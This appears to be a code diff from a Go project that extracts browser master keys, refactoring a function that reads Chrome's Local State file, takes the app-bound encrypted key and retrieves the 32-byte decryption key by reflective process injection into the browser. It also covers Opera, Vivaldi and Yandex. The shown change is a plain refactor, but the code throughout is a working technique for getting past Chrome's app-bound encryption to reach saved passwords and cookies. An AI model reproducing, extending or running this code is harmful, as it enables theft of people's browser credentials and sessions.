@@ -3,7 +3,6 @@
 package masterkey
 
 import (
-	"context"
 	"encoding/base64"
 	"encoding/binary"
 	"errors"
@@ -28,17 +27,13 @@ var appbPrefix = []byte{'A', 'P', 'P', 'B'}
 
 var errNoABEKey = errors.New("abe: Local State has no app_bound_encrypted_key")
 
-type abeRetriever struct{}
-
-func (abeRetriever) Version() Version { return V20 }
-
-func (abeRetriever) Retrieve(_ context.Context, loc Locator) ([]byte, error) {
+func askElevator(localStatePath, executable string, executableFallbacks []string, elevator *ABEElevator) ([]byte, error) {
 	// Non-ABE forks (Opera/Vivaldi/Yandex) carry no elevator; pre-v20 Chrome takes the errNoABEKey path below.
-	if loc.ABE == nil {
+	if elevator == nil {
 		return nil, errNotApplicable
 	}
 
-	encKey, err := loadEncryptedKey(loc.LocalState)
+	encKey, err := loadEncryptedKey(localStatePath)
 	if errors.Is(err, errNoABEKey) {
 		return nil, errNotApplicable
 	}
@@ -46,7 +41,7 @@ func (abeRetriever) Retrieve(_ context.Context, loc Locator) ([]byte, error) {
 		return nil, err
 	}
 
-	elevator, err := packElevator(loc.ABE)
+	packedElevator, err := packElevator(elevator)
 	if err != nil {
 		return nil, fmt.Errorf("abe: %w", err)
 	}
@@ -56,14 +51,14 @@ func (abeRetriever) Retrieve(_ context.Context, loc Locator) ([]byte, error) {
 		return nil, fmt.Errorf("abe: %w", err)
 	}
 
-	exePath, err := winapi.ExecutablePath(loc.Executable, loc.ExecutableFallbacks)
+	exePath, err := winapi.ExecutablePath(executable, executableFallbacks)
 	if err != nil {
 		return nil, fmt.Errorf("abe: %w", err)
 	}
 
 	env := map[string]string{
 		envEncKeyB64: base64.StdEncoding.EncodeToString(encKey),
-		envElevator:  base64.StdEncoding.EncodeToString(elevator),
+		envElevator:  base64.StdEncoding.EncodeToString(packedElevator),
 	}
 
 	inj := &injector.Reflective{}
@@ -74,14 +69,11 @@ func (abeRetriever) Retrieve(_ context.Context, loc Locator) ([]byte, error) {
 	if len(key) != 32 {
 		return nil, fmt.Errorf("abe: unexpected key length %d (want 32)", len(key))
 	}
-	log.Infof("abe: retrieved %s master key via reflective injection", loc.Executable)
+	log.Debugf("abe: retrieved %s master key via reflective injection", executable)
 	return key, nil
 }
 
 func loadEncryptedKey(localStatePath string) ([]byte, error) {
-	if localStatePath == "" {
-		return nil, errNoABEKey
-	}
 	data, err := os.ReadFile(localStatePath)
 	if err != nil {
 		return nil, fmt.Errorf("abe: read Local State: %w", err)
